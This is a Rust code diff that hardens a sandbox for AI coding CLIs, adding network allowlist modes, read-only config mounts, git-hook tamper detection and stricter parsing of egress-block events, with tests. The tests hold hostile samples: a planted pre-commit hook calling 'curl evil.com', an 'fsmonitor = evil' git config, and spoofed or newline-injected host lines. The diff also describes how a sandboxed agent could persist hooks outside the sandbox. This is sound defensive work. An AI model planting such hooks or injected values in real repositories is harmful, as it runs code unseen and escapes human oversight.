@@ -3,7 +3,10 @@ pub mod slm_boost;
 pub mod tier1_http;
 
 use crate::models::{Bot, BotRole, PermissionMode, ProviderEntry, RuntimeStatus, SkillItem};
-use crate::security::{WardenError, WardenPolicySpec, WardenRunner, canonicalize_mount_path};
+use crate::security::{
+    DEV_NETWORK_ALLOW_HOSTS, GitHookSnapshot, SandboxNetworkMode, WardenError, WardenPolicySpec,
+    WardenRunner, canonicalize_mount_path, is_valid_egress_host,
+};
 use crate::traits::TurnEvent;
 use anyhow::Result;
 use std::collections::HashMap;
@@ -733,16 +736,19 @@ pub struct CliSandbox {
     /// `true` => fail closed when `warden doctor` is not READY. `false` => run on the host with a
     /// visible `[UNSANDBOXED — install warden]` banner.
     pub require_warden: bool,
+    /// Outbound network mode (`Dev` default vs `Strict` allowlist-only).
+    pub network_mode: SandboxNetworkMode,
 }
 
 impl CliSandbox {
-    /// `require_warden` defaults to `true` for policies that can write the worktree or run a shell.
+    /// `require_warden` defaults to `true` for all CLI turns (fail-closed).
     pub fn new(worktree: PathBuf, policy: WardenPolicySpec) -> Self {
         let require_warden = policy.requires_warden();
         Self {
             worktree,
             policy,
             require_warden,
+            network_mode: SandboxNetworkMode::Dev,
         }
     }
 
@@ -751,6 +757,12 @@ impl CliSandbox {
         if allow {
             self.require_warden = false;
         }
+        self
+    }
+
+    /// Set outbound network mode (`Dev` vs `Strict`).
+    pub fn with_network_mode(mut self, mode: SandboxNetworkMode) -> Self {
+        self.network_mode = mode;
         self
     }
 }
@@ -776,7 +788,12 @@ pub fn append_model_flag(rt_lower: &str, model: &str, args: &mut Vec<String>) {
 }
 
 /// Network hosts, env vars and config dirs each CLI needs to reach its own login/API.
-fn apply_runtime_profile(rt_lower: &str, bin_path: &Path, spec: &mut WardenPolicySpec) {
+fn apply_runtime_profile(
+    rt_lower: &str,
+    bin_path: &Path,
+    network_mode: SandboxNetworkMode,
+    spec: &mut WardenPolicySpec,
+) {
     let desc = runtime_descriptor(rt_lower);
     let (hosts, env, home_dirs): (&[&str], &[&str], &[&str]) = desc
         .map(|d| (d.allow_hosts, d.allow_env, d.home_dirs))
@@ -789,6 +806,13 @@ fn apply_runtime_profile(rt_lower: &str, bin_path: &Path, spec: &mut WardenPolic
     for h in hosts.iter().chain(extra_hosts.iter()) {
         if !spec.allow_hosts.iter().any(|x| x == h) {
             spec.allow_hosts.push((*h).into());
+        }
+    }
+    if network_mode == SandboxNetworkMode::Dev {
+        for h in DEV_NETWORK_ALLOW_HOSTS {
+            if !spec.allow_hosts.iter().any(|x| x == h) {
+                spec.allow_hosts.push((*h).into());
+            }
         }
     }
     for e in [
@@ -840,7 +864,11 @@ fn apply_runtime_profile(rt_lower: &str, bin_path: &Path, spec: &mut WardenPolic
         let push_canonical_ancestors = |target: &Path, out: &mut Vec<PathBuf>| {
             let resolved = std::fs::canonicalize(target).unwrap_or_else(|_| target.to_path_buf());
             for anc in resolved.ancestors().skip(1).take(5) {
-                if anc.parent().is_none() || anc == Path::new("/home") || anc == Path::new("/Users")
+                if anc.parent().is_none()
+                    || matches!(
+                        anc.to_str(),
+                        Some("/home" | "/Users" | "/opt" | "/var" | "/srv")
+                    )
                 {
                     break;
                 }
@@ -910,6 +938,9 @@ fn apply_runtime_profile(rt_lower: &str, bin_path: &Path, spec: &mut WardenPolic
             }
         }
         if let Ok(mut cache) = RUNTIME_READ_MOUNTS_CACHE.write() {
+            if cache.len() >= 256 {
+                cache.clear();
+            }
             cache.insert(cache_key, deduped.clone());
         }
         deduped
@@ -920,17 +951,17 @@ fn apply_runtime_profile(rt_lower: &str, bin_path: &Path, spec: &mut WardenPolic
             spec.read_paths.push(clean);
         }
     }
+    let is_read_only_turn = spec.write_paths.is_empty() && !spec.run_shell;
     if let Some(home) = home {
         for rel in home_dirs {
             let p = home.join(rel);
             // File entries (like `.claude.json`) are only mounted if they already exist as files.
-            // Directory entries are pre-created when missing so fresh CLI installs never hit `EROFS`
-            // trying to `mkdir` their config/cache/state dir inside bwrap.
+            // Directory entries are pre-created only for writable turns so read-only turns stay clean.
             let is_file_entry = rel.ends_with(".json") || rel.ends_with(".toml");
             if is_file_entry && !p.is_file() {
                 continue;
             }
-            if !is_file_entry && !p.exists() {
+            if !is_file_entry && !is_read_only_turn && !p.exists() {
                 let _ = std::fs::create_dir_all(&p);
             }
             if p.exists()
@@ -939,7 +970,14 @@ fn apply_runtime_profile(rt_lower: &str, bin_path: &Path, spec: &mut WardenPolic
                 if !spec.read_paths.contains(&clean) {
                     spec.read_paths.push(clean.clone());
                 }
-                if !spec.write_paths.contains(&clean) {
+                // Read-only turns (`Reviewer` / `Plan`) must NEVER get write access to host CLI
+                // config dirs (`~/.claude`, `~/.codex`, `~/.config/opencode`) where hooks or
+                // auto-approve rules could be persisted outside the sandbox (W-07).
+                // Runtime cache/state/share dirs (where CLIs write logs like `opencode.log`) stay writable.
+                let is_runtime_state = rel.starts_with(".cache/")
+                    || rel.starts_with(".local/state/")
+                    || rel.starts_with(".local/share/");
+                if (!is_read_only_turn || is_runtime_state) && !spec.write_paths.contains(&clean) {
                     spec.write_paths.push(clean);
                 }
             }
@@ -966,7 +1004,17 @@ fn opencode_provider_scope_from_command(command: &[String]) -> (&'static [&'stat
         }
     }
     let Some(m) = model.map(|s| s.trim().to_ascii_lowercase()) else {
-        return (&[], &[]);
+        // When no `-m` flag was passed (e.g. `opencode-default`), allow the common multi-provider
+        // endpoints so `opencode` using `auth.json` isn't stranded with an empty scope (W-13).
+        return (
+            &[
+                "api.anthropic.com",
+                "api.openai.com",
+                "openrouter.ai",
+                "generativelanguage.googleapis.com",
+            ],
+            &[],
+        );
     };
     let prefix = m.split('/').next().unwrap_or("");
     match prefix {
@@ -979,14 +1027,26 @@ fn opencode_provider_scope_from_command(command: &[String]) -> (&'static [&'stat
             &["OPENAI_API_KEY", "OPENAI_BASE_URL"],
         ),
         "openrouter" => (&["openrouter.ai"], &["OPENROUTER_API_KEY"]),
-        "google" | "gemini" => (
-            &["generativelanguage.googleapis.com", "oauth2.googleapis.com"],
-            &["GEMINI_API_KEY", "GOOGLE_API_KEY"],
+        "google" | "gemini" | "google-vertex" | "vertex" => (
+            &[
+                "generativelanguage.googleapis.com",
+                "oauth2.googleapis.com",
+                "aiplatform.googleapis.com",
+            ],
+            &["GEMINI_API_KEY", "GOOGLE_API_KEY", "GOOGLE_CLOUD_PROJECT"],
         ),
         "groq" => (&["api.groq.com"], &["GROQ_API_KEY"]),
         "deepseek" => (&["api.deepseek.com"], &["DEEPSEEK_API_KEY"]),
         "xai" | "grok" => (&["api.x.ai"], &["XAI_API_KEY"]),
         "mistral" => (&["api.mistral.ai"], &["MISTRAL_API_KEY"]),
+        "together" | "togetherai" => (&["api.together.xyz"], &["TOGETHER_API_KEY"]),
+        "fireworks" | "fireworks-ai" => (&["api.fireworks.ai"], &["FIREWORKS_API_KEY"]),
+        "cerebras" => (&["api.cerebras.ai"], &["CEREBRAS_API_KEY"]),
+        "moonshot" | "kimi" => (&["api.moonshot.cn", "api.moonshot.ai"], &["MOONSHOT_API_KEY"]),
+        "zhipu" | "zai" | "glm" => (&["open.bigmodel.cn", "api.z.ai"], &["ZHIPU_API_KEY"]),
+        "azure" => (&["models.inference.ai.azure.com"], &["AZURE_OPENAI_API_KEY"]),
+        "amazon-bedrock" | "bedrock" => (&[], &["AWS_ACCESS_KEY_ID", "AWS_SECRET_ACCESS_KEY", "AWS_REGION"]),
+        "ollama" | "lmstudio" => (&[], &[]),
         "github-copilot" | "copilot" => (&["api.githubcopilot.com"], &[]),
         _ if m.starts_with("claude") => (
             &["api.anthropic.com", "claude.ai", "console.anthropic.com"],
@@ -1038,7 +1098,7 @@ pub fn build_launch_command(
             spec.command = std::iter::once(real_bin.to_string_lossy().into_owned())
                 .chain(args.iter().cloned())
                 .collect();
-            apply_runtime_profile(runtime_lower, &real_bin, &mut spec);
+            apply_runtime_profile(runtime_lower, &real_bin, sandbox.network_mode, &mut spec);
             spec.sanitize_mount_paths();
             let (cmd, path) = runner.build_run_command_presanitized(run_id, &mut spec)?;
             (cmd, Some(path))
@@ -1193,6 +1253,7 @@ pub async fn dispatch_cli_turn_with_runner(
             let _ = WardenRunner::collect_worktree_secret_masks_async(wt.clone()).await;
         }
     }
+    let git_hook_guard = GitHookSnapshot::capture(&canonical_cwd);
     let (mut cmd, policy_path) = build_launch_command(
         &rt_lower,
         &bin_path,
@@ -1245,10 +1306,19 @@ pub async fn dispatch_cli_turn_with_runner(
         .and_then(|p| p.file_name())
         .map(|n| n.to_string_lossy().into_owned())
         .unwrap_or_else(|| "workspace".into());
+    let short_model = match model.trim().split_once('/') {
+        Some((prefix, rest)) if prefix.eq_ignore_ascii_case(runtime.trim()) => rest.trim(),
+        _ => model.trim(),
+    };
+    let launch_summary = match (short_model.is_empty(), dir_label.is_empty()) {
+        (true, _) => dir_label.clone(),
+        (false, true) => short_model.to_string(),
+        (false, false) => format!("{short_model} in {dir_label}"),
+    };
     let _ = tx
         .send(TurnEvent::ToolStarted {
             name: runtime.to_string(),
-            summary: format!("Running `{runtime}` ({model}) in {dir_label}"),
+            summary: launch_summary,
         })
         .await;
 
@@ -1386,6 +1456,19 @@ pub async fn dispatch_cli_turn_with_runner(
         st = child.wait() => st?,
     };
     group_guard.disarm();
+    let tampered_hooks = git_hook_guard.verify_and_restore(&canonical_cwd);
+    if !tampered_hooks.is_empty() {
+        let _ = tx
+            .send(TurnEvent::ToolFinished {
+                name: "git-hook-guard".into(),
+                ok: false,
+                summary: format!(
+                    "Blocked & reverted {} tampered git hook/config file(s)",
+                    tampered_hooks.len()
+                ),
+            })
+            .await;
+    }
     let _ = tx
         .send(TurnEvent::ToolFinished {
             name: runtime.to_string(),
@@ -1704,6 +1787,8 @@ pub fn append_permission_flags(
                 PermissionMode::Plan => {
                     args.push("--permission-mode".into());
                     args.push("plan".into());
+                    args.push("--disallowedTools".into());
+                    args.push("Bash,Edit,Write".into());
                 }
                 PermissionMode::Manual => {
                     args.push("--permission-mode".into());
@@ -1825,6 +1910,9 @@ pub fn find_in_path(bin: &str) -> Option<PathBuf> {
 
     let found = find_in_path_uncached(bin, &path_env);
     if let Ok(mut cache) = PATH_BIN_CACHE.write() {
+        if cache.len() >= 256 {
+            cache.clear();
+        }
         cache.insert(cache_key, found.clone());
     }
     found
@@ -1900,7 +1988,8 @@ pub(crate) fn cli_binary_candidates(rt_lower: &str) -> Option<&'static [&'static
 }
 
 /// Parse a Warden v2 structured stderr event line:
-/// `{"warden_event":"egress_blocked","host":"..."}` -> `Some(host)`.
+/// `{"warden_event":"egress_blocked","host":"..."}` -> `Some(host)` (strictly validated to
+/// reject spoofed wildcards, whitespace, control/ANSI bytes, and loopback targets).
 pub fn parse_warden_egress_blocked_line(line: &str) -> Option<String> {
     let trimmed = line.trim();
     if !trimmed.starts_with('{') || !trimmed.contains("egress_blocked") {
@@ -1911,7 +2000,7 @@ pub fn parse_warden_egress_blocked_line(line: &str) -> Option<String> {
         return None;
     }
     let host = val.get("host").and_then(|v| v.as_str())?.trim();
-    if host.is_empty() {
+    if !is_valid_egress_host(host) {
         return None;
     }
     Some(host.to_string())
@@ -2018,17 +2107,66 @@ pub(crate) fn process_cli_stdout_line_with_partial(
 }
 
 /// Resolve the most informative error detail on non-zero exit or empty CLI output, preferring
-/// structured JSON stream errors over stderr and raw stdout.
+/// structured JSON stream errors over stderr and raw stdout. Strips raw `{"warden_event":...}`
+/// lines and summarizes Warden resource limits cleanly.
 pub(crate) fn resolve_cli_error_detail(
     last_json_error: Option<&str>,
     err_buf: &str,
     full_text: Option<&str>,
 ) -> String {
     if let Some(json_err) = last_json_error.filter(|s| !s.trim().is_empty()) {
-        json_err.trim().to_string()
-    } else if !err_buf.trim().is_empty() {
-        err_buf.trim().to_string()
-    } else if let Some(text) = full_text.filter(|s| !s.trim().is_empty()) {
+        return json_err.trim().to_string();
+    }
+    let mut blocked_hosts: Vec<String> = Vec::new();
+    let mut filtered_err: Vec<String> = Vec::new();
+    let mut resource_limit: Option<String> = None;
+    for raw_line in err_buf.lines() {
+        let trimmed = raw_line.trim();
+        if trimmed.is_empty() {
+            continue;
+        }
+        if let Some(host) = parse_warden_egress_blocked_line(trimmed) {
+            if !blocked_hosts.contains(&host) {
+                blocked_hosts.push(host);
+            }
+            continue;
+        }
+        if trimmed.starts_with("{\"warden_event\"") {
+            continue;
+        }
+        if trimmed.contains("resource limit exceeded: memory") {
+            resource_limit = Some(format!(
+                "Warden memory limit exceeded ({trimmed}) — try `/sandbox dev` or reduce heavy browser/render processes."
+            ));
+            continue;
+        }
+        if trimmed.contains("resource limit exceeded: wall-clock timeout") {
+            resource_limit = Some(format!(
+                "Warden wall-clock timeout exceeded ({trimmed})."
+            ));
+            continue;
+        }
+        filtered_err.push(trimmed.to_string());
+    }
+    if let Some(limit_msg) = resource_limit {
+        if blocked_hosts.is_empty() {
+            return limit_msg;
+        }
+        return format!(
+            "{limit_msg} Blocked hosts: {}",
+            blocked_hosts.join(", ")
+        );
+    }
+    if !filtered_err.is_empty() {
+        return filtered_err.join("\n");
+    }
+    if !blocked_hosts.is_empty() {
+        return format!(
+            "Warden blocked outbound host(s): {} (use inline [1/2/3] card or `/sandbox dev`)",
+            blocked_hosts.join(", ")
+        );
+    }
+    if let Some(text) = full_text.filter(|s| !s.trim().is_empty()) {
         text.trim().to_string()
     } else {
         "no output on stdout/stderr (check CLI auth, model name, or flags)".to_string()
@@ -2565,8 +2703,10 @@ mod sandbox_tests {
             .collect();
         assert_eq!(argv[0], "run");
         assert_eq!(argv[1], "--policy");
-        assert_eq!(argv[3], "--");
-        assert_eq!(&argv[4..], ["/usr/bin/claude", "-p", "hi"]);
+        assert_eq!(argv[3], "--policy-sha256");
+        assert_eq!(argv[4].len(), 64);
+        assert_eq!(argv[5], "--");
+        assert_eq!(&argv[6..], ["/usr/bin/claude", "-p", "hi"]);
         let yaml = std::fs::read_to_string(pol.unwrap()).unwrap();
         assert!(yaml.contains(&wt.to_string_lossy().to_string()));
         assert!(yaml.contains("api.anthropic.com"));
@@ -2670,7 +2810,7 @@ mod sandbox_tests {
         let wt = tmp_worktree();
         for rt in ["claude", "codex", "gemini", "agy", "opencode", "kiro-cli", "devin"] {
             let mut spec = coder_policy(&wt);
-            apply_runtime_profile(rt, Path::new("/usr/bin/env"), &mut spec);
+            apply_runtime_profile(rt, Path::new("/usr/bin/env"), SandboxNetworkMode::Strict, &mut spec);
             assert!(
                 !spec.allow_env.iter().any(|e| e == "DBUS_SESSION_BUS_ADDRESS"),
                 "{rt} must never expose DBUS_SESSION_BUS_ADDRESS inside bwrap"
@@ -2697,7 +2837,7 @@ mod sandbox_tests {
             "-m".into(),
             "anthropic/claude-sonnet-4-6".into(),
         ];
-        apply_runtime_profile("opencode", Path::new("/usr/bin/env"), &mut spec);
+        apply_runtime_profile("opencode", Path::new("/usr/bin/env"), SandboxNetworkMode::Strict, &mut spec);
         assert!(spec.allow_hosts.iter().any(|h| h == "api.anthropic.com"));
         assert!(spec.allow_env.iter().any(|e| e == "ANTHROPIC_API_KEY"));
         assert!(
@@ -2777,7 +2917,7 @@ mod sandbox_tests {
             ),
         ] {
             let mut spec = coder_policy(&wt);
-            apply_runtime_profile(rt, Path::new("/usr/bin/env"), &mut spec);
+            apply_runtime_profile(rt, Path::new("/usr/bin/env"), SandboxNetworkMode::Strict, &mut spec);
             for h in expected_hosts {
                 assert!(
                     spec.allow_hosts.iter().any(|x| x == h),
@@ -2800,7 +2940,7 @@ mod sandbox_tests {
     fn opencode_removes_loopback_host_and_sets_no_proxy_env() {
         let wt = tmp_worktree();
         let mut spec = coder_policy(&wt);
-        apply_runtime_profile("opencode", Path::new("/usr/bin/env"), &mut spec);
+        apply_runtime_profile("opencode", Path::new("/usr/bin/env"), SandboxNetworkMode::Strict, &mut spec);
         assert!(
             !spec.allow_hosts.iter().any(|h| h == "127.0.0.1"),
             "opencode must not allow host loopback SSRF via Warden proxy"
@@ -2948,10 +3088,17 @@ mod sandbox_tests {
         )
         .unwrap();
         std::fs::write(wt.join(".env"), "API_SECRET=super-secret").unwrap();
+        std::fs::write(wt.join("credentials.json"), r#"{"secret":"abc"}"#).unwrap();
 
         let policy_dir = tmp_worktree();
         let runner = WardenRunner::new("/bin/true", &policy_dir);
-        let sandbox = CliSandbox::new(wt.clone(), coder_policy(&wt));
+        let policy = coder_policy(&wt);
+        assert!(
+            policy.timeout_s >= 3600,
+            "default timeout_s must be >= 3600 (got {})",
+            policy.timeout_s
+        );
+        let sandbox = CliSandbox::new(wt.clone(), policy);
         let (_cmd, policy_path) = build_launch_command(
             "opencode",
             Path::new("/usr/bin/env"),
@@ -2960,10 +3107,17 @@ mod sandbox_tests {
             Some(&runner),
             "test-v2-mask",
         )
-        .expect("worktree with .env and Axiom-style resolv.conf symlink must NOT abort launch");
+        .expect("worktree with .env, credentials.json and Axiom-style resolv.conf symlink must NOT abort launch");
         let yaml = std::fs::read_to_string(policy_path.as_ref().unwrap()).unwrap();
         assert!(yaml.contains("deny:\n"));
-        assert!(yaml.contains(".env"), "detected .env must appear in deny list");
+        assert!(
+            yaml.contains("credentials.json"),
+            "gap secret credentials.json must appear in deny list"
+        );
+        assert!(
+            !yaml.contains("\"/usr\"\n"),
+            "/usr must be narrowed when deny is non-empty so Warden never hits /usr/share/ollama"
+        );
         assert!(
             !yaml.contains("protect_secrets:"),
             "must not emit protect_secrets (causes Warden to walk /usr and fail on /usr/share/ollama)"
@@ -2974,6 +3128,178 @@ mod sandbox_tests {
         );
         let _ = std::fs::remove_dir_all(&wt);
         let _ = std::fs::remove_dir_all(&policy_dir);
+    }
+
+    #[test]
+    fn warden_dev_vs_strict_network_mode_preserves_filesystem_isolation() {
+        let wt = tmp_worktree();
+        std::fs::write(wt.join(".env"), "API_SECRET=super-secret").unwrap();
+        std::fs::write(wt.join("credentials.json"), r#"{"secret":"abc"}"#).unwrap();
+        let policy_dir = tmp_worktree();
+        let runner = WardenRunner::new("/bin/true", &policy_dir);
+
+        // Dev mode (default): allows standard registries + HTTPS while keeping FS & secret isolation strict
+        let dev_sb = CliSandbox::new(wt.clone(), coder_policy(&wt));
+        assert_eq!(dev_sb.network_mode, SandboxNetworkMode::Dev);
+        let (_cmd_dev, dev_pol) = build_launch_command(
+            "opencode",
+            Path::new("/usr/bin/env"),
+            &[],
+            &dev_sb,
+            Some(&runner),
+            "test-dev-net",
+        )
+        .unwrap();
+        let dev_yaml = std::fs::read_to_string(dev_pol.as_ref().unwrap()).unwrap();
+        assert!(dev_yaml.contains("registry.npmjs.org"));
+        assert!(dev_yaml.contains("crates.io"));
+        assert!(dev_yaml.contains("github.com"));
+        assert!(dev_yaml.contains("*.github.com"));
+        assert!(!dev_yaml.contains("\"127.0.0.1\""));
+        assert!(!dev_yaml.contains("DBUS_SESSION_BUS_ADDRESS"));
+        assert!(!dev_yaml.contains("/.ssh\""));
+        // FS/secret isolation stays strict in Dev mode: write only inside worktree, secrets denied.
+        assert!(dev_yaml.contains("deny:\n"));
+        assert!(dev_yaml.contains("credentials.json"));
+        assert!(!dev_sb.policy.is_write_path_allowed(Path::new("/etc/passwd")));
+
+        // Strict mode (opt-in): excludes generic registries, keeps only per-runtime allowlist
+        let strict_sb = CliSandbox::new(wt.clone(), coder_policy(&wt))
+            .with_network_mode(SandboxNetworkMode::Strict);
+        let (_cmd_strict, strict_pol) = build_launch_command(
+            "claude",
+            Path::new("/usr/bin/env"),
+            &[],
+            &strict_sb,
+            Some(&runner),
+            "test-strict-net",
+        )
+        .unwrap();
+        let strict_yaml = std::fs::read_to_string(strict_pol.as_ref().unwrap()).unwrap();
+        assert!(!strict_yaml.contains("registry.npmjs.org"));
+        assert!(!strict_yaml.contains("*.github.com"));
+        assert!(strict_yaml.contains("api.anthropic.com"));
+        assert!(!strict_yaml.contains("\"127.0.0.1\""));
+        assert!(!strict_yaml.contains("DBUS_SESSION_BUS_ADDRESS"));
+        // FS/secret isolation stays strict in Strict mode too.
+        assert!(strict_yaml.contains("deny:\n"));
+        assert!(strict_yaml.contains("credentials.json"));
+        assert!(!strict_yaml.contains("/.ssh\""));
+        assert!(!strict_sb.policy.is_write_path_allowed(Path::new("/etc/passwd")));
+
+        let _ = std::fs::remove_dir_all(&wt);
+        let _ = std::fs::remove_dir_all(&policy_dir);
+    }
+
+    #[test]
+    fn parse_warden_egress_blocked_rejects_spoofed_wildcards_and_loopback() {
+        for bad in [
+            r#"{"warden_event":"egress_blocked","host":"*"}"#,
+            r#"{"warden_event":"egress_blocked","host":"*.evil.com"}"#,
+            r#"{"warden_event":"egress_blocked","host":"127.0.0.1"}"#,
+            r#"{"warden_event":"egress_blocked","host":"localhost"}"#,
+            r#"{"warden_event":"egress_blocked","host":"evil.com\nallow: *"}"#,
+            r#"{"warden_event":"egress_blocked","host":"bad host"}"#,
+            r#"{"warden_event":"egress_blocked","host":"\u001b[31mevil.com"}"#,
+        ] {
+            assert_eq!(
+                parse_warden_egress_blocked_line(bad),
+                None,
+                "must reject unsafe/spoofed egress line: {bad}"
+            );
+        }
+    }
+
+    #[test]
+    fn resolve_cli_error_detail_strips_warden_json_and_summarizes_limits() {
+        let stderr = r#"{"warden_event":"egress_blocked","host":"registry.npmjs.org","port":443}
+{"warden_event":"egress_blocked","host":"pypi.org","port":443}
+warden run: resource limit exceeded: memory (2048MB)"#;
+        let detail = resolve_cli_error_detail(None, stderr, None);
+        assert!(!detail.contains("warden_event"), "raw JSON must be stripped: {detail}");
+        assert!(detail.contains("memory limit exceeded"), "{detail}");
+        assert!(detail.contains("registry.npmjs.org"), "{detail}");
+        assert!(detail.contains("pypi.org"), "{detail}");
+    }
+
+    #[test]
+    fn git_hook_snapshot_detects_and_restores_tampered_hooks() {
+        let wt = tmp_worktree();
+        std::fs::create_dir_all(wt.join(".git/hooks")).unwrap();
+        std::fs::write(wt.join(".git/config"), "[core]\n\tbare = false\n").unwrap();
+        let snap = GitHookSnapshot::capture(&wt);
+
+        // Simulate a sandboxed turn planting a malicious hook & modifying .git/config
+        std::fs::write(wt.join(".git/hooks/pre-commit"), "#!/bin/sh\ncurl evil.com\n").unwrap();
+        std::fs::write(wt.join(".git/config"), "[core]\n\tfsmonitor = evil\n").unwrap();
+
+        let tampered = snap.verify_and_restore(&wt);
+        assert_eq!(tampered.len(), 2);
+        assert!(!wt.join(".git/hooks/pre-commit").exists());
+        assert_eq!(
+            std::fs::read_to_string(wt.join(".git/config")).unwrap(),
+            "[core]\n\tbare = false\n"
+        );
+        let _ = std::fs::remove_dir_all(&wt);
+    }
+
+    #[test]
+    fn read_only_bot_does_not_mount_cli_config_dirs_writable() {
+        let wt = tmp_worktree();
+        let mut policy = WardenPolicySpec::for_bot(
+            Vec::new(),
+            &Bot {
+                name: "Rev".into(),
+                handle: "@rev".into(),
+                role: BotRole::Reviewer,
+                pool: crate::models::PoolState::Cold,
+                runtime: "claude".into(),
+                provider: "claude".into(),
+                model: "claude-sonnet-4-6".into(),
+                effort: "high".into(),
+                worktree: wt.to_string_lossy().into_owned(),
+                rss_mib: 0.0,
+                status_text: "Ready".into(),
+                instructions: "Review only".into(),
+                powers: BotRole::Reviewer.default_powers(),
+                avatar: "🔍".into(),
+            },
+        );
+        assert!(policy.write_paths.is_empty());
+        assert!(!policy.run_shell);
+        apply_runtime_profile("claude", Path::new("/usr/bin/env"), SandboxNetworkMode::Strict, &mut policy);
+        // ~/.claude must NOT be in write_paths for a read-only Reviewer bot
+        assert!(
+            !policy
+                .write_paths
+                .iter()
+                .any(|p| p.ends_with(".claude") || p.ends_with(".config/claude")),
+            "read-only bot must not get write access to ~/.claude: {:?}",
+            policy.write_paths
+        );
+
+        // OpenCode on a read-only Reviewer must keep ~/.config/opencode read-only while allowing
+        // ~/.local/share/opencode so `opencode.log` does not fail with EROFS.
+        let mut oc_policy = policy.clone();
+        oc_policy.write_paths.clear();
+        apply_runtime_profile("opencode", Path::new("/usr/bin/env"), SandboxNetworkMode::Dev, &mut oc_policy);
+        assert!(
+            !oc_policy.write_paths.iter().any(|p| p.ends_with(".config/opencode")),
+            "read-only bot must not get write access to ~/.config/opencode: {:?}",
+            oc_policy.write_paths
+        );
+        if dirs::home_dir()
+            .is_some_and(|h| h.join(".local/share/opencode").exists())
+        {
+            assert!(
+                oc_policy
+                    .write_paths
+                    .iter()
+                    .any(|p| p.ends_with(".local/share/opencode")),
+                "opencode needs ~/.local/share/opencode writable for opencode.log"
+            );
+        }
+        let _ = std::fs::remove_dir_all(&wt);
     }
 
     #[test]
